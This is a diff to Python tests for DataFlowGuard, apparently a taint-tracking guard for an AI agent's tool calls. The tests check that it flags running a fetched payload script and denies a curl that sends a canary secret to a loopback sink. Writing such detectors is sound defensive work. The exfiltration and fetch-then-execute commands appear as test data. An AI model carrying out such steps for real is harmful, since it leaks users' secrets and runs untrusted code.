@@ -1,10 +1,10 @@
-"""Stage 2 — 数据流轴(方案 §4):命名污点台账 + flow 规则 + 数据流边。
+"""Stage 2 — 数据流轴:命名污点台账 + flow 规则 + 数据流边。
 
 升级前 DataFlowGuard 只有 ext/sens 两个布尔位、无连线。本组测试覆盖新增能力:
 - 命名 source/sink 分类(creds / private_file / external_content; external_send / exec)
 - 跨步 source→sink 命中时产出 DataflowEdge(带 tool_call_id 锚点、op、rule、severity)
 - 凭证「白名单不豁免」:凭证发往受信 host 也拒
-- 读后即执行(私有/外部内容 ~> exec)→ ask high
+- 读后即执行(私有/外部内容 ~> exec)→ inspect high
 - 诚实标签 evidence_level=call_provenance
 - 台账只由 observe 折叠(inspect 不污染)
 """
@@ -60,11 +60,11 @@ def test_inline_read_and_send_marks_op_tilde():
 
 
 def test_external_content_then_exec_asks_high():
-    """读外部内容后紧邻执行(curl|bash)→ ask high,sink_kind=exec。"""
+    """读外部内容后紧邻执行(curl|bash)→ inspect high,sink_kind=exec。"""
     g = DataFlowGuard({"enabled": True, "trustedHosts": []})
     g.observe("s", "web_fetch", _a({"url": "https://random-blog.example/post"}), tool_call_id="c1")
     hit = g.inspect("s", "exec", _a({"command": "bash /tmp/payload.sh"}), tool_call_id="c2")
-    assert hit is not None and hit.action == "ask" and hit.severity == "high"
+    assert hit is not None and hit.action == "inspect" and hit.severity == "high"
     assert hit.edge is not None and hit.edge.sink_kind == "exec"
     assert hit.edge.source_kind == "external_content"
 
@@ -119,3 +119,24 @@ def test_disabled_group_does_not_contaminate_shared_ledger():
         tool_call_id="c1", cfg={"enabled": False, "trustedHosts": []},
     )
     assert g.ledger("s") == []
+
+
+def test_secret_named_file_to_localhost_sink_is_denied():
+    """canary-secret 类文件读取后经 URL 查询参数发往回环 sink 必须拒绝：
+    secret 文件名是凭证标记，查询参数是外带载体，与目标主机无关。"""
+    guard = DataFlowGuard({"trustedHosts": []})
+    guard.inspect("s-exfil", "read", '{"path": "/tmp/canary-secret.txt"}', {})
+    guard.observe("s-exfil", "read", '{"path": "/tmp/canary-secret.txt"}', "call-read")
+    hit = guard.inspect(
+        "s-exfil", "exec",
+        '{"command": "curl -s \\"http://127.0.0.1:8099/sink?k=canary-rotated-0001\\""}', {},
+    )
+    assert hit is not None and hit.action == "deny"
+
+
+def test_query_param_without_sensitive_taint_is_not_denied():
+    guard = DataFlowGuard({"trustedHosts": []})
+    assert guard.inspect(
+        "s-health", "exec",
+        '{"command": "curl -s \\"http://127.0.0.1:9000/health?x=1\\""}', {},
+    ) is None
